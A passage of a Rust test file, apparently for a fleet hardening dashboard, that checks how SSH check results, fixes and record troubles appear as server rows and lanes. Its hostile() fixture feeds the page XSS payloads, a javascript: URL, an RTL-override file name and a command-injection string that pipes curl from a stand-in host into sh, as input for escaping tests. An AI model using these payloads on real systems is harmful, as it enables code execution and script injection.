@@ -1,0 +1,1033 @@
+//! The list of servers, from lines of a record to the answer that the page gets.
+
+use std::collections::BTreeMap;
+use std::fs;
+use std::path::{Path, PathBuf};
+use std::time::{Duration, Instant};
+
+use checks::Library;
+use evidence::{Event, Kind, State, Writer, ZERO_FINGERPRINT};
+use gateway::scope::{Scope, parse};
+use protocol::plan_block::{format_utc, parse_utc};
+use serde_json::{Value, json};
+
+use crate::fold::Fold;
+use crate::follow::{Follow, Paths, unix_now};
+use crate::list::{Hidden, List, Live, Progress, Silence, hidden, shown};
+use crate::source::{Trouble, View};
+use crate::support::{LOGIN, TempDir, append, complete, event, planned, result, run, whole};
+
+const ROOT: &str = "ssh-root-login-off";
+const EMPTY: &str = "ssh-empty-passwords-off";
+/// 2026-12-24T09:41:00Z.
+const NOW: u64 = 1_798_105_260;
+const HOUR: u64 = 60 * 60;
+const DAY: u64 = 24 * HOUR;
+const KEY: &str =
+    "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJJMxwkNMB5ymiGms7byjP5enLOf1/+LHWnDXBMI/E8S";
+
+fn time(seconds: u64) -> String {
+    format_utc(seconds).unwrap()
+}
+
+/// The time so many hours before now.
+fn ago(hours: u64) -> String {
+    time(NOW - hours * HOUR)
+}
+
+/// A scope file with these servers, all with the profile of the runs in `support`.
+fn scope(names: &[&str]) -> Scope {
+    parse(&scope_text(names)).unwrap()
+}
+
+fn scope_text(names: &[&str]) -> String {
+    let tables = names.iter().map(|name| {
+        format!(
+            "[[target]]\nname = \"{name}\"\nhost = \"{name}.example\"\nhost_key = \"{KEY}\"\n\
+             profile = \"strict\"\n"
+        )
+    });
+    tables.collect()
+}
+
+/// A record in memory, as one fold.
+struct Record {
+    fold: Fold,
+    seq: u64,
+    scope: Scope,
+}
+
+impl Record {
+    fn new(names: &[&str]) -> Record {
+        Record {
+            fold: Fold::default(),
+            seq: 0,
+            scope: scope(names),
+        }
+    }
+
+    /// Adds the lines as the gateway writes them for the machines of the scope file.
+    fn add(&mut self, events: impl IntoIterator<Item = Event>) {
+        for mut event in events {
+            if let Some(hosts) = event.outputs["hosts"].as_object_mut() {
+                for (name, host) in hosts {
+                    if let Some(target) = self.scope.get(name) {
+                        *host = target.identity();
+                    }
+                }
+            }
+            self.seq += 1;
+            let line = event.to_line(self.seq, ZERO_FINGERPRINT);
+            self.fold.line(&serde_json::from_str(&line).unwrap());
+        }
+    }
+
+    /// A complete run of `check` on these servers, each with the lines of its checks.
+    fn check(&mut self, time: &str, servers: &[(&str, &[(&str, &str)])]) {
+        let on: Vec<&str> = servers.iter().map(|(name, _)| *name).collect();
+        let id = format!("run-{}", self.seq);
+        self.add([run(time, "check", &id, "started", "strict", &on)]);
+        for (server, checks) in servers {
+            for (check, state) in *checks {
+                self.add([match *check {
+                    "" => whole(time, "check", &id, server, "check_failed", state),
+                    check => result(time, "check", &id, server, check, state),
+                }]);
+            }
+        }
+        self.add([run(time, "check", &id, "complete", "strict", &on)]);
+    }
+
+    fn retest(&mut self, time: &str, server: &str, checks: &[(&str, &str)]) {
+        let id = format!("run-{}", self.seq);
+        self.add([run(time, "retest", &id, "started", "", &[server])]);
+        for (check, state) in checks {
+            self.add([result(time, "retest", &id, server, check, state)]);
+        }
+        self.add([run(time, "retest", &id, "complete", "", &[server])]);
+    }
+
+    /// A plan for `LOGIN`, and then these `outcome` or `intent` lines of its `apply` and `reverse`.
+    fn fix(&mut self, server: &str, id: &str, lines: &[(&str, &str, &str)]) {
+        self.add([planned(lines[0].0, id, server)]);
+        for (time, action, state) in lines {
+            let (kind, state) = match State::from_name(state) {
+                None => (Kind::Intent, None),
+                state => (Kind::Outcome, state),
+            };
+            let outputs = json!({});
+            self.add([event(time, kind, action, id, Some(server), outputs, state)]);
+        }
+    }
+
+    fn list(&self, live: &Live) -> List {
+        self.list_of(live, true, NOW)
+    }
+
+    fn list_of(&self, live: &Live, whole: bool, now: u64) -> List {
+        let view = View {
+            fold: &self.fold,
+            whole,
+            checked: if whole { 100 } else { 40 },
+            total: 100,
+            taken_back: None,
+        };
+        shown(&view, &self.scope, &Library::built_in().unwrap(), live, now)
+    }
+
+    fn row(&self, server: &str) -> Value {
+        self.list(&Live::default()).servers[server].clone()
+    }
+}
+
+/// The lane as text, with the times as hours before now: `clean 40-10, gap 10-now`.
+fn drawn(row: &Value) -> String {
+    let hours = |time: &Value| match time.as_u64() {
+        None => "now".to_string(),
+        Some(time) => ((NOW - time) / HOUR).to_string(),
+    };
+    let pieces = row["lane"].as_array().unwrap().iter().map(|piece| {
+        let kind = piece["kind"].as_str().unwrap();
+        let word = piece["word"].as_str().unwrap_or_default();
+        let name = match kind {
+            "known" => word.to_string(),
+            _ => format!("{kind} {word}").trim_end().to_string(),
+        };
+        format!("{name} {}-{}", hours(&piece["from"]), hours(&piece["to"]))
+    });
+    pieces.collect::<Vec<_>>().join(", ")
+}
+
+fn marks(row: &Value) -> String {
+    let marks = row["marks"].as_array().unwrap().iter().map(|mark| {
+        let at = (NOW - mark["at"].as_u64().unwrap()) / HOUR;
+        format!("{} {at}", mark["kind"].as_str().unwrap())
+    });
+    marks.collect::<Vec<_>>().join(", ")
+}
+
+const CLEAN: &[(&str, &str)] = &[(LOGIN, "clean"), (ROOT, "clean")];
+const BAD: &[(&str, &str)] = &[(LOGIN, "finding"), (ROOT, "clean")];
+const TWO: &[(&str, &str)] = &[(LOGIN, "finding"), (ROOT, "finding")];
+const FAILED: &[(&str, &str)] = &[("", "unreachable")];
+
+/// Each row names what a wrong list says.
+#[test]
+fn the_lane_and_the_row_say_the_same() {
+    type Fill = fn(&mut Record);
+    let cases: [(&str, Fill, &str, &str); 17] = [
+        (
+            "one clean line over a pause of days",
+            |r| {
+                r.check(&ago(90), &[("a", CLEAN)]);
+                r.check(&ago(54), &[("a", CLEAN)]);
+                r.check(&ago(10), &[("a", CLEAN)]);
+            },
+            "clean",
+            "clean 90-54, gap 54-10, clean 10-10, since clean 10-now",
+        ),
+        (
+            "a re-test makes a run younger",
+            |r| {
+                r.check(&ago(50), &[("a", CLEAN)]);
+                r.retest(&ago(20), "a", &[(LOGIN, "clean")]);
+                r.check(&ago(10), &[("a", CLEAN)]);
+            },
+            "clean",
+            "clean 50-20, gap 20-10, clean 10-10, since clean 10-now",
+        ),
+        (
+            "an old problem goes away",
+            |r| r.check(&ago(40), &[("a", BAD)]),
+            "problem old",
+            "problem 40-40, since problem 40-now",
+        ),
+        (
+            "an old server is clean",
+            |r| r.check(&ago(40), &[("a", CLEAN)]),
+            "not_checked old",
+            "clean 40-40, since clean 40-4, gap 4-now",
+        ),
+        (
+            "a clean re-test makes an old run count",
+            |r| {
+                r.check(&ago(40), &[("a", CLEAN)]);
+                r.retest(&ago(1), "a", &[(LOGIN, "clean")]);
+            },
+            "not_checked old",
+            "clean 40-40, since clean 40-4, gap 4-now",
+        ),
+        (
+            "a clean re-test over an old problem is clean",
+            |r| {
+                r.check(&ago(40), &[("a", BAD)]);
+                r.retest(&ago(1), "a", &[(LOGIN, "clean")]);
+            },
+            "not_checked old",
+            "problem 40-40, gap 40-now",
+        ),
+        (
+            "two problems join over a look that found none",
+            |r| {
+                r.check(&ago(80), &[("a", BAD)]);
+                r.retest(&ago(41), "a", &[(LOGIN, "clean")]);
+                r.check(&ago(4), &[("a", BAD)]);
+            },
+            "problem",
+            "problem 80-80, gap 80-4, problem 4-4, since problem 4-now",
+        ),
+        (
+            "a change between two checks has a known time",
+            |r| {
+                r.check(&ago(16), &[("a", CLEAN)]);
+                r.check(&ago(10), &[("a", BAD)]);
+                r.check(&ago(4), &[("a", FAILED)]);
+            },
+            "check_failed",
+            "clean 16-16, gap 16-10, problem 10-10, gap 10-4, check_failed 4-4, \
+             since check_failed 4-now",
+        ),
+        (
+            "a problem over a week has a hole",
+            |r| {
+                r.check(&ago(200), &[("a", BAD)]);
+                r.check(&ago(10), &[("a", BAD)]);
+            },
+            "problem",
+            "problem 200-10, since problem 10-now",
+        ),
+        (
+            "a re-test that reached nobody is a check",
+            |r| {
+                r.check(&ago(10), &[("a", CLEAN)]);
+                r.add([
+                    run(&ago(5), "retest", "x", "started", "", &["a"]),
+                    whole(&ago(5), "retest", "x", "a", "check_failed", "unreachable"),
+                    run(&ago(5), "retest", "x", "complete", "", &["a"]),
+                ]);
+            },
+            "clean",
+            "clean 10-10, since clean 10-now",
+        ),
+        (
+            "a clean run from a wrong clock has a place",
+            |r| {
+                r.check(&ago(10), &[("a", CLEAN)]);
+                r.check(&time(NOW + HOUR), &[("a", CLEAN)]);
+            },
+            "not_checked old",
+            "clean 10-10, gap 10-now",
+        ),
+        (
+            "a problem from a wrong clock is not shown",
+            |r| {
+                r.check(&ago(10), &[("a", CLEAN)]);
+                r.check(&time(NOW + HOUR), &[("a", BAD)]);
+            },
+            "problem old",
+            "clean 10-10, gap 10-now, since problem now-now",
+        ),
+        (
+            "a time that nobody can read is a time",
+            |r| r.check("yesterday", &[("a", BAD)]),
+            "problem old",
+            "gap 499473-now, since problem now-now",
+        ),
+        (
+            "a clock a little ahead loses its check",
+            |r| r.check(&time(NOW + 60), &[("a", CLEAN)]),
+            "clean",
+            "clean 0-0, since clean 0-now",
+        ),
+        (
+            "a clock that went back turns the lane",
+            |r| {
+                r.check(&ago(10), &[("a", BAD)]);
+                r.check(&ago(20), &[("a", CLEAN)]);
+            },
+            "clean",
+            "problem 10-10, clean 10-10, since clean 10-now",
+        ),
+        (
+            "a server that nobody checked has a lane",
+            |r| r.check(&ago(10), &[("b", CLEAN)]),
+            "not_checked never",
+            "",
+        ),
+        (
+            "a run that was stopped counts",
+            |r| {
+                r.check(&ago(10), &[("a", CLEAN)]);
+                r.add([
+                    run(&ago(5), "check", "x", "started", "strict", &["a"]),
+                    result(&ago(5), "check", "x", "a", LOGIN, "finding"),
+                    run(&ago(5), "check", "x", "stopped", "strict", &["a"]),
+                ]);
+            },
+            "clean",
+            "clean 10-10, since clean 10-now",
+        ),
+    ];
+    for (fault, fill, says, lane) in cases {
+        let mut record = Record::new(&["a"]);
+        fill(&mut record);
+        let row = record.row("a");
+        let mut word = row["word"].as_str().unwrap().to_string();
+        for key in ["old", "never"] {
+            if row[key] == true {
+                word += &format!(" {key}");
+            }
+        }
+        assert_eq!(word, says, "{fault}: {row}");
+        if row["never"] != true {
+            assert_eq!(drawn(&row), lane, "{fault}");
+        }
+    }
+}
+
+/// A re-test of several checks is one check of the server, also when a run ended beside it.
+#[test]
+fn a_re_test_is_one_moment() {
+    let mut record = Record::new(&["a"]);
+    record.check(&ago(10), &[("a", TWO)]);
+    record.retest(&ago(5), "a", &[(LOGIN, "clean"), (ROOT, "clean")]);
+    let identity = record.scope.targets[0].identity();
+    let words = |record: &Record| -> Vec<_> {
+        let moments = record.fold.moments("a", "strict", &identity);
+        moments.iter().map(|m| crate::lane::name(m.word)).collect()
+    };
+    assert_eq!(words(&record), ["problem", "clean"]);
+
+    record.add([
+        run(&ago(4), "retest", "r", "started", "", &["a"]),
+        run(&ago(4), "check", "c", "started", "strict", &["a"]),
+        result(&ago(4), "check", "c", "a", LOGIN, "finding"),
+        result(&ago(4), "check", "c", "a", ROOT, "clean"),
+        result(&ago(3), "retest", "r", "a", ROOT, "clean"),
+        run(&ago(3), "check", "c", "complete", "strict", &["a"]),
+        result(&ago(2), "retest", "r", "a", LOGIN, "clean"),
+    ]);
+    assert_eq!(words(&record), ["problem", "clean", "problem", "clean"]);
+}
+
+/// A mark needs its own line, and a fix that was undone does not leave the lane high.
+#[test]
+fn only_a_line_of_the_record_makes_a_mark() {
+    const T: [u64; 3] = [6, 4, 2];
+    type Lines = &'static [(u64, &'static str, &'static str)];
+    let applied: Lines = &[(T[0], "apply", "intent"), (T[0], "apply", "applied")];
+    let cases: [(&str, Lines, Option<&str>, &str, &str); 7] = [
+        (
+            "a fix that only started is kept",
+            &applied[..1],
+            None,
+            "",
+            "problem 10-10, since problem 10-now",
+        ),
+        (
+            "a kept fix is not shown",
+            applied,
+            Some("kept"),
+            "kept 6",
+            "problem 10-6, kept 6-now",
+        ),
+        (
+            "a fix that failed is undone",
+            &[(T[0], "apply", "intent"), (T[1], "apply", "failed")],
+            None,
+            "",
+            "problem 10-10, since problem 10-now",
+        ),
+        (
+            "a fix whose reverse failed is undone",
+            &[
+                (T[0], "apply", "intent"),
+                (T[1], "apply", "failed"),
+                (T[2], "reverse", "failed"),
+            ],
+            None,
+            "",
+            "problem 10-10, since problem 10-now",
+        ),
+        (
+            "an undone fix is not shown at its start",
+            &[
+                (T[0], "apply", "intent"),
+                (T[1], "apply", "failed"),
+                (T[2], "reverse", "reversed"),
+            ],
+            Some("undone"),
+            "undone 6",
+            "problem 10-10, since problem 10-now",
+        ),
+        (
+            "a kept fix that was undone stays high",
+            &[
+                (T[0], "apply", "applied"),
+                (T[1], "reverse", "intent"),
+                (T[2], "reverse", "reversed"),
+            ],
+            Some("undone"),
+            "kept 6, back 2",
+            "problem 10-6, kept 6-4, gap 4-2, since problem 2-now",
+        ),
+        (
+            "a kept fix whose reverse failed stays high",
+            &[
+                (T[0], "apply", "applied"),
+                (T[1], "reverse", "intent"),
+                (T[2], "reverse", "failed"),
+            ],
+            None,
+            "kept 6",
+            "problem 10-6, kept 6-4, gap 4-now",
+        ),
+    ];
+    for (fault, lines, fix, mark, lane) in cases {
+        let mut record = Record::new(&["a"]);
+        record.check(&ago(10), &[("a", BAD)]);
+        let times: Vec<String> = lines.iter().map(|(hours, _, _)| ago(*hours)).collect();
+        let lines: Vec<_> = lines
+            .iter()
+            .zip(&times)
+            .map(|((_, action, state), time)| (time.as_str(), *action, *state))
+            .collect();
+        record.fix("a", "p-1", &lines);
+        let row = record.row("a");
+        assert_eq!(row["word"], "problem", "{fault}");
+        assert_eq!(row["fix"], json!(fix), "{fault}");
+        assert_eq!(marks(&row), mark, "{fault}");
+        assert_eq!(drawn(&row), lane, "{fault}");
+        assert_eq!(drawn(&row["parts"][0]), lane, "{fault}, below the server");
+
+        // The next check says what is true, and the text about the fix goes.
+        record.check(&ago(1), &[("a", CLEAN)]);
+        let row = record.row("a");
+        assert_eq!((&row["word"], &row["fix"]), (&json!("clean"), &json!(null)));
+        assert!(drawn(&row).ends_with("clean 1-1, since clean 1-now"));
+    }
+
+    // One of two problems is fixed: the server never looks clean.
+    let mut record = Record::new(&["a"]);
+    record.check(&ago(10), &[("a", TWO)]);
+    let applied = ago(6);
+    record.fix("a", "p-1", &[(&applied, "apply", "applied")]);
+    let row = record.row("a");
+    assert_eq!(
+        (marks(&row).as_str(), &row["fix"]),
+        ("part 6", &json!("kept"))
+    );
+    assert_eq!(drawn(&row), "problem 10-10, since problem 10-now");
+    let part = |check: &str| {
+        let parts = row["parts"].as_array().unwrap();
+        drawn(parts.iter().find(|part| part["check"] == check).unwrap())
+    };
+    assert_eq!(part(LOGIN), "problem 10-6, kept 6-now");
+    assert_eq!(part(ROOT), "problem 10-10, since problem 10-now");
+
+    // A check found the server clean with the fix, and then the fix was undone.
+    let mut record = Record::new(&["a"]);
+    record.check(&ago(10), &[("a", BAD)]);
+    record.fix("a", "p-1", &[(&applied, "apply", "applied")]);
+    record.check(&ago(5), &[("a", CLEAN)]);
+    let reversed = ago(2);
+    let outputs = json!({});
+    record.add([event(
+        &reversed,
+        Kind::Outcome,
+        "reverse",
+        "p-1",
+        Some("a"),
+        outputs,
+        State::from_name("reversed"),
+    )]);
+    let row = record.row("a");
+    assert_eq!(
+        (marks(&row).as_str(), &row["fix"]),
+        ("kept 6, back 2", &json!("undone"))
+    );
+    assert_eq!(
+        drawn(&row),
+        "problem 10-6, kept 6-5, clean 5-5, since clean 5-2, gap 2-now"
+    );
+
+    // The fix of one check was kept for long, and then it leaves beside the fix of another check.
+    let (kept, reverse) = (ago(18), ago(4));
+    let before = "problem 20-18, kept 18-16, clean 16-16, gap 16-10, ";
+    let root_only: &[(&str, &str)] = &[(LOGIN, "clean"), (ROOT, "finding")];
+    let line = |time: &str, action: &str, id: &str, state: &str| {
+        let state = State::from_name(state);
+        event(time, Kind::Outcome, action, id, Some("a"), json!({}), state)
+    };
+    // A kept fix for `ROOT`.
+    let fixed = |hours: u64, id: &str| {
+        let mut plan = planned(&ago(hours), id, "a");
+        plan.outputs["plan"]["check"] = json!(ROOT);
+        [plan, line(&ago(hours), "apply", id, "applied")]
+    };
+    for (fault, before, second, state, fix, after) in [
+        (
+            "a fix that is undone leaves another one high",
+            before,
+            6,
+            "reversed",
+            Some("undone"),
+            "problem 10-6, kept 6-4, gap 4-now",
+        ),
+        (
+            "a reverse that failed leaves another fix high, or the text about it",
+            before,
+            6,
+            "failed",
+            None,
+            "problem 10-6, kept 6-4, gap 4-now",
+        ),
+        (
+            "a kept fix hides that another one was undone",
+            before,
+            2,
+            "reversed",
+            Some("kept"),
+            "problem 10-10, since problem 10-now",
+        ),
+        (
+            "a fix from before the first check leaves another one high",
+            "",
+            6,
+            "reversed",
+            Some("undone"),
+            "problem 10-6, kept 6-4, gap 4-now",
+        ),
+    ] {
+        let mut record = Record::new(&["a"]);
+        if !before.is_empty() {
+            record.check(&ago(20), &[("a", BAD)]);
+        }
+        record.fix("a", "p-1", &[(&kept, "apply", "applied")]);
+        if !before.is_empty() {
+            record.check(&ago(16), &[("a", CLEAN)]);
+        }
+        record.check(&ago(10), &[("a", root_only)]);
+        let leaves = line(&reverse, "reverse", "p-1", state);
+        if second > 4 {
+            record.add(fixed(second, "p-2"));
+            record.add([leaves]);
+        } else {
+            record.add([leaves]);
+            record.add(fixed(second, "p-2"));
+        }
+        let row = record.row("a");
+        assert_eq!(drawn(&row), format!("{before}{after}"), "{fault}");
+        assert_eq!(row["fix"], json!(fix), "{fault}");
+
+        // After the next check, a fix makes the lane high again.
+        record.check(&ago(1), &[("a", root_only)]);
+        record.add(fixed(0, "p-3"));
+        let lane = drawn(&record.row("a"));
+        assert!(lane.ends_with("-0, kept 0-now"), "{fault}: {lane}");
+    }
+
+    // The plan is older than the first check of this machine.
+    let mut record = Record::new(&["a"]);
+    record.fix("a", "p-1", &[(&applied, "apply", "applied")]);
+    record.check(&ago(1), &[("a", BAD)]);
+    let row = record.row("a");
+    assert_eq!((marks(&row).as_str(), &row["fix"]), ("", &json!(null)));
+}
+
+/// A server whose lines are not read yet looks checked, unchecked or never checked.
+#[test]
+fn a_server_that_is_not_read_yet_has_no_word() {
+    let mut record = Record::new(&["a", "b"]);
+    record.fold = Fold::of_newest();
+    record.check(&ago(10), &[("a", CLEAN)]);
+    let list = record.list_of(&Live::default(), false, NOW);
+    assert_eq!(
+        list.servers["b"],
+        json!({"name": "b", "not_read_yet": true})
+    );
+    assert_eq!(list.servers["a"]["word"], "clean");
+    assert_eq!(
+        (&list.shared["whole"], &list.shared["percent"]),
+        (&json!(false), &json!(40))
+    );
+}
+
+/// The worst problem comes first, a problem says the good state in no other form, and a text of the
+/// server stays short.
+#[test]
+fn the_parts_of_a_row_are_in_the_order_of_the_report() {
+    let mut record = Record::new(&["a"]);
+    let checks: &[(&str, &str)] = &[
+        ("cron-d-perms", "check_failed"),
+        (EMPTY, "finding"),
+        ("no-such-check", "finding"),
+        ("ssh-max-startups", "clean"),
+        ("ssh-use-pam", "not_checked"),
+    ];
+    record.check(&ago(3), &[("a", checks)]);
+    let row = record.row("a");
+    let parts: Vec<&str> = row["parts"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|part| part["check"].as_str().unwrap())
+        .collect();
+    assert_eq!(parts, [EMPTY, "no-such-check", "cron-d-perms"]);
+    assert_eq!(
+        row["parts"][0]["title"],
+        "SSH refuses accounts with an empty password"
+    );
+    assert_eq!(
+        row["count"],
+        json!({"problem": 2, "check_failed": 1, "not_checked": 1, "clean": 1, "all": 5})
+    );
+
+    let items: Vec<Value> = (0..30)
+        .map(|n| json!({"key": format!("item {n}")}))
+        .collect();
+    let mut line = result(&ago(1), "retest", "r", "a", EMPTY, "finding");
+    line.outputs["items"] = json!(items);
+    record.add([run(&ago(1), "retest", "r", "started", "", &["a"]), line]);
+    let row = record.row("a");
+    let part = &row["parts"][0];
+    assert_eq!(part["items"].as_array().unwrap().len(), 20);
+    assert_eq!(part["more_items"], 10);
+}
+
+/// Four checks a day for 30 days stay on the lane, and 12 in an hour do not all.
+#[test]
+fn many_checks_are_thinned() {
+    let mut record = Record::new(&["a"]);
+    for minutes in (0..40 * 24 * 12).rev().map(|n| n * 5) {
+        record.check(&time(NOW - minutes * 60), &[("a", &[(LOGIN, "clean")])]);
+    }
+    let row = record.row("a");
+    let known = &row["lane"][0];
+    assert_eq!(known["from"], NOW - (40 * 24 * 60 - 5) * 60);
+    let checks = known["checks"].as_array().unwrap();
+    assert!(checks.iter().all(|t| t.as_u64().unwrap() >= NOW - 30 * DAY));
+    assert!(
+        (29 * 24 + 288..=29 * 24 + 292).contains(&checks.len()),
+        "{}",
+        checks.len()
+    );
+    assert_eq!(checks.last(), Some(&json!(NOW)));
+}
+
+fn broken() -> Trouble {
+    Trouble::Broken {
+        file: PathBuf::from("/var/lib/seawall/record/evidence-000003.jsonl"),
+        line: 4182,
+        reason: "the fingerprint of the line before does not fit".to_string(),
+    }
+}
+
+/// A trouble leaves a word, a check, a count or a time in the answer.
+#[test]
+fn a_trouble_leaves_only_the_names() {
+    let scope = scope(&["a", "b"]);
+    let of = |trouble: &Trouble| {
+        let read = (41, 100);
+        hidden(Some(&scope), Hidden::Record { trouble, read })
+    };
+    let lost = Trouble::Lost {
+        seq: 9,
+        fingerprint: "SHA256:x".to_string(),
+    };
+    for (list, trouble) in [
+        (
+            of(&Trouble::Reading),
+            json!({"kind": "reading", "percent": 41}),
+        ),
+        (
+            of(&broken()),
+            json!({
+                "kind": "broken",
+                "file": "evidence-000003.jsonl",
+                "line": 4182,
+                "reason": "the fingerprint of the line before does not fit",
+            }),
+        ),
+        (of(&lost), json!({"kind": "lost", "line": 9})),
+        (
+            of(&Trouble::Unreadable("denied\u{202E}".to_string())),
+            json!({"kind": "unreadable", "reason": "denied‹U+202E›"}),
+        ),
+    ] {
+        let follow = Follow::of("t", list);
+        let mut answer = follow.all();
+        answer.as_object_mut().unwrap().remove("version");
+        assert_eq!(
+            answer,
+            json!({"trouble": trouble, "names": ["a", "b"], "servers": [], "all": true})
+        );
+    }
+    let list = hidden(None, Hidden::Scope("no file"));
+    assert_eq!(
+        (list.names.len(), list.servers.len(), list.shared),
+        (
+            0,
+            0,
+            json!({"trouble": {"kind": "scope", "reason": "no file"}})
+        )
+    );
+}
+
+/// The thread reads nothing after its first look, or shows a server under a state that is gone.
+#[test]
+fn the_list_follows_the_files() {
+    let dir = TempDir::new();
+    let scope_file = dir.0.join("scope.toml");
+    fs::create_dir(dir.record()).unwrap();
+    let mut writer = Writer::open(dir.record(), 1 << 20).unwrap();
+    let scope = scope(&["a"]);
+    let mut check = |hours: u64, checks: &[(&str, &str)]| {
+        let mut events = complete(&time(unix_now() - hours * HOUR), "r", "a", checks);
+        events[0].outputs["hosts"]["a"] = scope.targets[0].identity();
+        append(&mut writer, &events);
+    };
+    check(2, CLEAN);
+    fs::write(&scope_file, scope_text(&["a"])).unwrap();
+    let follow = Follow::start(
+        Paths {
+            record: dir.record(),
+            scope: scope_file,
+            socket: dir.0.join("socket"),
+        },
+        || false,
+    );
+    let mut answer = follow.all();
+    let mut until = |word: &str| {
+        let from = Instant::now();
+        while answer["servers"][0]["word"] != word {
+            assert!(from.elapsed() < Duration::from_secs(60), "{word}: {answer}");
+            let since = answer["version"].as_str().unwrap();
+            let news = follow.wait(since, Duration::from_secs(60), || true);
+            answer = news.unwrap();
+        }
+    };
+    until("clean");
+    check(1, BAD);
+    until("problem");
+}
+
+// The saved answers that the tests of the page use.
+
+const NAMES: [&str; 14] = [
+    "app-01",
+    "app-02",
+    "backup-replica-7f9c2d-eu-west-1a.internal.example",
+    "cache-01",
+    "db-01",
+    "gap-01",
+    "log-01",
+    "mail-01",
+    "new-01",
+    "old-01",
+    "shop-01",
+    "vpn-01",
+    "web-01",
+    "web-02",
+];
+
+/// Servers of every kind, with four checks a day for 40 days.
+fn fleet() -> Record {
+    let library = Library::built_in().unwrap();
+    let all: Vec<&str> = library
+        .profile("strict")
+        .unwrap()
+        .iter()
+        .map(|c| c.id())
+        .collect();
+    let mut record = Record::new(&NAMES);
+    let plans = [
+        (
+            30,
+            "mail-01",
+            vec![(ago(30), "apply", "intent"), (ago(30), "apply", "applied")],
+        ),
+        (
+            50,
+            "shop-01",
+            vec![
+                (ago(50), "apply", "intent"),
+                (ago(50), "apply", "failed"),
+                (ago(50), "reverse", "reversed"),
+            ],
+        ),
+    ];
+    let mut plans = plans.to_vec();
+    for hours in (0..=40 * 24 / 6).rev().map(|n| n * 6 + 1) {
+        plans.retain(|(at, server, lines)| {
+            if *at <= hours {
+                return true;
+            }
+            let lines: Vec<_> = lines.iter().map(|(t, a, s)| (t.as_str(), *a, *s)).collect();
+            record.fix(server, &format!("p-{server}"), &lines);
+            false
+        });
+        let last = hours == 1;
+        let mut lines: Vec<(&str, Vec<(&str, &str)>)> = Vec::new();
+        for name in NAMES {
+            let wrong: &[(&str, &str)] = match name {
+                "new-01" => continue,
+                "old-01" if hours < 80 => continue,
+                "gap-01" if (60..200).contains(&hours) => continue,
+                "vpn-01" if hours > 70 => continue,
+                "web-01" if hours < 9 => &[(LOGIN, "finding"), (EMPTY, "finding")],
+                "web-01" if hours < 100 => &[(LOGIN, "finding")],
+                "web-02" if hours < 3 => &[(ROOT, "finding")],
+                "db-01" if hours < 8 => &[("", "unreachable")],
+                "cache-01" if hours < 300 => {
+                    &[("cron-d-perms", "not_checked"), (ROOT, "not_checked")]
+                }
+                "log-01" => &[(LOGIN, "finding")],
+                "mail-01" if (30..60).contains(&hours) => &[(LOGIN, "finding")],
+                "shop-01" if hours < 120 => &[(LOGIN, "finding")],
+                "app-02" if hours == 1 => &[("cron-d-perms", "check_failed")],
+                _ => &[],
+            };
+            let ids = if last { &all[..] } else { &[LOGIN, ROOT][..] };
+            let failed = wrong.iter().any(|(check, _)| check.is_empty());
+            let good = ids
+                .iter()
+                .filter(|id| !failed && !wrong.iter().any(|(w, _)| w == *id));
+            let mut own: Vec<_> = good.map(|id| (*id, "clean")).collect();
+            own.extend_from_slice(wrong);
+            lines.push((name, own));
+        }
+        let lines: Vec<_> = lines.iter().map(|(name, own)| (*name, &own[..])).collect();
+        record.check(&ago(hours), &lines);
+    }
+    // After the last check.
+    let applied = time(NOW - 20 * 60);
+    record.fix("log-01", "p-log-01", &[(&applied, "apply", "applied")]);
+    record
+}
+
+/// A few servers for the answers that differ only in what is the same for all servers.
+fn few() -> Record {
+    let mut record = Record::new(&["app-01", "db-01", "new-01", "web-01"]);
+    for hours in [54, 30, 6] {
+        let day = [("app-01", CLEAN), ("db-01", CLEAN), ("web-01", BAD)];
+        record.check(&ago(hours), &day);
+    }
+    record
+}
+
+/// One server whose finding has five hostile texts.
+fn hostile() -> Record {
+    let mut record = Record::new(&["kiosk-01"]);
+    record.add([run(
+        &ago(2),
+        "check",
+        "h",
+        "started",
+        "strict",
+        &["kiosk-01"],
+    )]);
+    let mut line = result(&ago(2), "check", "h", "kiosk-01", "cron-d-perms", "finding");
+    line.outputs["items"] = HOSTILE.iter().map(|key| json!({"key": key})).collect();
+    line.outputs["items"][2]["key"] = json!("A".repeat(1024 * 1024));
+    record.add([
+        line,
+        run(&ago(2), "check", "h", "complete", "strict", &["kiosk-01"]),
+    ]);
+    record
+}
+
+const HOSTILE: [&str; 5] = [
+    "<img src=x onerror=\"document.title='owned'\"><script>document.title='owned'</script>",
+    "javascript:document.title='owned' https://example.invalid/?k=1",
+    "",
+    "backup\u{202E}hs.lru\u{202C}.txt",
+    "root$(curl example.invalid|sh);`id`",
+];
+
+/// The saved answers, by file name.
+fn answers() -> BTreeMap<&'static str, Value> {
+    let answer = |list: List| {
+        let mut answer = Follow::of("saved", list).all();
+        if answer.get("now").is_some() {
+            answer["now"] = json!(NOW);
+        }
+        answer["user"] = json!("anna");
+        answer["role"] = json!("approver");
+        answer
+    };
+    let fleet = fleet();
+    let normal = Live::default();
+    let silent = |since| Live {
+        silence: Some(Silence { since }),
+        run: None,
+    };
+    let running = Live {
+        silence: None,
+        run: Some(Progress {
+            id: "run".to_string(),
+            begun: 2,
+            total: 4,
+            checking: vec!["db-01".to_string()],
+        }),
+    };
+
+    let mut clean = Record::new(&["app-01", "db-01", "mail-01", "web-01", "web-02"]);
+    let ids = Library::built_in().unwrap();
+    let ids: Vec<_> = ids
+        .profile("strict")
+        .unwrap()
+        .iter()
+        .map(|c| (c.id(), "clean"))
+        .collect();
+    for hours in (0..=40 * 24 / 6).rev().map(|n| n * 6 + 1) {
+        let own: &[(&str, &str)] = if hours == 1 { &ids } else { CLEAN };
+        let names = clean
+            .scope
+            .targets
+            .iter()
+            .map(|t| t.name.clone())
+            .collect::<Vec<_>>();
+        let on: Vec<_> = names.iter().map(|name| (name.as_str(), own)).collect();
+        clean.check(&ago(hours), &on);
+    }
+
+    let mut older = Record::new(&["app-01", "db-01", "web-01"]);
+    older.fold = Fold::of_newest();
+    for hours in [100, 76, 52, 28, 4] {
+        older.check(&ago(hours), &[("app-01", CLEAN), ("web-01", BAD)]);
+    }
+
+    let mut hostile = answer(hostile().list(&normal));
+    hostile["user"] = json!(crate::text::safe(HOSTILE[4]));
+
+    let hidden = |trouble: &Trouble| {
+        let read = (41, 100);
+        answer(hidden(Some(&fleet.scope), Hidden::Record { trouble, read }))
+    };
+    BTreeMap::from([
+        ("fleet", answer(fleet.list(&normal))),
+        ("running", answer(few().list(&running))),
+        ("silent", answer(few().list(&silent(Some(NOW - 45 * 60))))),
